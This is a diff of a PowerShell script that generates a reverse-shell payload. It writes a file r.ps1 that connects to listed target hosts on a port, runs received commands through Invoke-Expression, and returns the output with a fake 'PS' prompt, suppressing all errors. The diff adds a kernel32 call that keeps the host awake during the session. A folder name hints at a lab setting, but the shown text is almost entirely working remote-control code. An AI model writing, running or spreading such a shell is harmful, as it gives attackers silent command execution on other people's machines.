@@ -16,6 +16,7 @@ $targets=$targets|Select-Object -Unique
 $tl=($targets|ForEach-Object{'"'+($_ -replace '"','')+'"'}) -join ','
 $pl=@'
 $ErrorActionPreference="SilentlyContinue"
+try{Add-Type -MemberDefinition '[DllImport("kernel32.dll")]public static extern uint SetThreadExecutionState(uint f);' -Name P -Namespace W -EA SilentlyContinue;[W.P]::SetThreadExecutionState(2147483651)|Out-Null}catch{}
 $targets=@(__T__)
 $dp=__P__
 foreach($t in $targets){$h=$t;$p=$dp
@@ -29,6 +30,7 @@ foreach($t in $targets){$h=$t;$p=$dp
    elseif($cmd.Trim()){try{$out=(Invoke-Expression $cmd 2>&1|Out-String)}catch{$out=""}}
    $r=$e.GetBytes($out+"PS "+(Get-Location).Path+"> ");$s.Write($r,0,$r.Length);$s.Flush()}}
  }finally{$c.Close()};break}
+try{[W.P]::SetThreadExecutionState(2147483648)|Out-Null}catch{}
 '@
 $pl=$pl.Replace('__T__',$tl).Replace('__P__',[string]$Port)
 $sp=Join-Path $LabDir "r.ps1";Set-Content -Path $sp -Value $pl -Encoding ASCII
